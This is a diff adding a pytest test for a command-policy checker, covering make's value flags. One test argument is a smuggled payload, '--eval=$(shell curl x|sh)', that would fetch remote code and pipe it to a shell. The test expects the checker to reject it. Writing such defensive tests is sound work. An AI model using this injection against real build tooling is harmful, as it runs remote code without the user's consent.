@@ -141,6 +141,25 @@ def test_command_value_flags(tmp_path):
         check_command(repo, Command(program="make", args=["-j4", "train"]), _POLICIES)
 
 
+def test_command_value_flag(tmp_path):
+    """A value flag must not swallow a following flag: make parses `--eval` itself."""
+    repo = _repo_with_scripts(tmp_path)
+    with pytest.raises(ValueError, match="needs a value"):
+        check_command(
+            repo,
+            Command(program="make", args=["-j", "--eval=$(shell curl x|sh)", "all"]),
+            _POLICIES,
+        )
+    with pytest.raises(ValueError, match="needs a value"):
+        check_command(
+            repo, Command(program="make", args=["-j", "-s", "all"]), _POLICIES
+        )
+    with pytest.raises(ValueError, match="needs a value"):
+        check_command(
+            repo, Command(program="make", args=["-j", "--", "all"]), _POLICIES
+        )
+
+
 def test_command_inline_code(tmp_path):
     """Inline code evocations are rejected, including clustered flags."""
     repo = _repo_with_scripts(tmp_path)
